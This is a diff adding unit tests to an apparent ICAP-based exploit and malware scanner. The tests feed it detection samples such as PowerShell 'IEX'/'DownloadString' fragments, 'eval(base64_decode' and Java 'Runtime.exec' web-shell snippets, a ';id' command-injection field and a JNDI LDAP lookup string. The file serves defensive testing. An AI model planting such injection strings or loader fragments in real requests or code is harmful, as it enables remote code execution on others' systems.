@@ -7,6 +7,7 @@ from __future__ import annotations
 
 import gzip
 from pathlib import Path
+import random
 import re
 import socket
 import sys
@@ -20,6 +21,7 @@ import zlib
 REPO_ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(REPO_ROOT / "daemon" / "karamazov-avd"))
 
+import file_heuristics  # noqa: E402
 from file_heuristics import unpack  # noqa: E402
 from icap_server import KaramazovICAPServer, _decode_content, detect_reqmod_exploit  # noqa: E402
 from scanner import _EICAR_BYTES, PipelineScanner  # noqa: E402
@@ -46,6 +48,40 @@ class TestLongCharacterReferences(unittest.TestCase):
     def test_leading_zeros_are_still_decoded(self) -> None:
         self.assertEqual(detect_reqmod_exploit(GET, b"&#" + b"0" * 5000 + b"36;{jndi:ldap://203.0.113.5/a}"),
                          "reqmod_jndi_injection")
+
+
+class TestScanShortcuts(unittest.TestCase):
+    def test_words_looked_for_first_are_in_every_match(self) -> None:
+        samples = (b"Invoke-Expression x", b"y.DownloadString(z)", b"DownloadString' (", b"[Convert]::FromBase64String (x)",
+                   b"eval( base64_decode ( x", b"new ActiveXObject x", b"WScript.Shell x", b"eval(atob (x", b"powershell IEX x",
+                   b"abcdefgh IEX x", b"Runtime.getRuntime().exec (request.getParameter (x", b"new  ProcessBuilder(request.getParameter(x")
+        seen = set()
+        for sample in samples:
+            for text in (sample, sample.upper(), sample.lower(), b"\xff\n" + sample + b"\xff"):
+                for pattern in file_heuristics._NEEDS:
+                    found = pattern.search(text) is not None
+                    self.assertEqual(file_heuristics._Text(text).has(pattern), found, (pattern.pattern, text))
+                    if found:
+                        seen.add(pattern)
+        self.assertEqual(seen, set(file_heuristics._NEEDS))
+
+
+class TestUploadsOfPackedFiles(unittest.TestCase):
+    """Half of all photos and archives over 256 KB held a pair such as "|sh" by chance, and were blocked."""
+
+    def test_random_uploads_pass(self) -> None:
+        post = b"POST /up HTTP/1.1\r\nContent-Type: image/jpeg\r\n\r\n"
+        for seed in range(12):
+            self.assertIsNone(detect_reqmod_exploit(post, random.Random(seed).randbytes(256 << 10)), seed)
+
+    def test_an_attack_beside_a_file_is_still_seen(self) -> None:
+        photo = random.Random(1).randbytes(50_000)
+        part = b'\r\n--b\r\nContent-Disposition: form-data; name="c"\r\n\r\n'
+        for kind, body in ((b"multipart/form-data; boundary=b", part + photo + part + b";id\r\n--b--"),
+                           (b"application/x-www-form-urlencoded", photo[:300] + b"&c=;id"),
+                           (b"image/jpeg", photo + JNDI)):
+            with self.subTest(kind):
+                self.assertIsNotNone(detect_reqmod_exploit(b"POST / HTTP/1.1\r\nContent-Type: " + kind + b"\r\n\r\n", body))
 
 
 def raw_deflate(data: bytes) -> bytes:
